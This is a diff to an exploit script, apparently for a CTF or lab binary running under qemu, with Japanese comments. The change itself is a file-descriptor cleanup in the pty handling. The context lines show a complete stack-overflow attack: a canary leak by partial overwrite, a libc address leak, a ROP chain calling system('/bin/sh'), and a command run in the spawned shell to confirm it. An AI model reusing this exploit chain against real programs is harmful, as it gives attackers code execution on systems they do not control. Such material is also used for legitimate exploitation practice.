@@ -57,24 +57,27 @@ def attempt(libc):
     m, s = pty.openpty()
     set_tty_canonical(s)   # ^D を EOF として使う（raw だと read が 0 を返さない）
     p = subprocess.Popen(argv(BIN), stdin=s, stdout=s, stderr=s, close_fds=True)
+    # 親は slave を持たない。持ち続けると子が死んでも master に EOF/EIO が来ず、
+    # read_for が自分のタイムアウトまで待ってしまう（実測: 子の死後 180 秒 blocked）。
+    os.close(s)
 
     # 1) カナリア leak: buf[264]=LSB を 'B' で上書き、後続 7 バイト(canary[1..7])を漏らす
     echo = _send_chunk(m, b"A" * OFF_CANARY + b"B")
     if len(echo) < OFF_CANARY + 1 + 7:
-        p.kill(); os.close(m); os.close(s); return None, "canary leak short"
+        p.kill(); os.close(m); return None, "canary leak short"
     canary = u64(b"\x00" + echo[OFF_CANARY + 1:OFF_CANARY + 1 + 7])
 
     # 2) libc leak: buf を 280 バイト埋め、saved RIP(=libc) を漏らす
     echo = _send_chunk(m, b"A" * OFF_RIP)
     libc_bytes = echo[OFF_RIP:OFF_RIP + 6]
     if len(libc_bytes) < 6:
-        p.kill(); os.close(m); os.close(s); return None, "libc leak short"
+        p.kill(); os.close(m); return None, "libc leak short"
     libc_addr = libc_base(p.pid)      # ゲストの libc は qemu プロセスの maps から取る
     if libc_addr is None:
-        p.kill(); os.close(m); os.close(s); return None, "no libc base"
+        p.kill(); os.close(m); return None, "no libc base"
     libc.address = libc_addr
     if libc.address & 0xFFF:
-        p.kill(); os.close(m); os.close(s); return None, f"base unaligned {hex(libc.address)}"
+        p.kill(); os.close(m); return None, f"base unaligned {hex(libc.address)}"
 
     rop = ROP(libc)
     pop_rdi = rop.find_gadget(["pop rdi", "ret"])[0]
@@ -90,7 +93,7 @@ def attempt(libc):
         p64(pop_rdi), p64(binsh), p64(ret), p64(system),
     )
     if any(b in BAD for b in payload):
-        p.kill(); os.close(m); os.close(s); return None, "badchars(retry)"
+        p.kill(); os.close(m); return None, "badchars(retry)"
 
     os.write(m, payload)
     time.sleep(0.1)
@@ -105,7 +108,7 @@ def attempt(libc):
     os.write(m, f"id;hostname;echo${{IFS}}{stage_marker(6)}${{IFS}}OK\n".encode())
     time.sleep(0.4)
     out = read_for(m, 2.0)
-    p.kill(); os.close(m); os.close(s)
+    p.kill(); os.close(m)
 
     if f"{stage_marker(6)} OK".encode() in out or b"uid=" in out:
         return (libc.address, canary, out), None
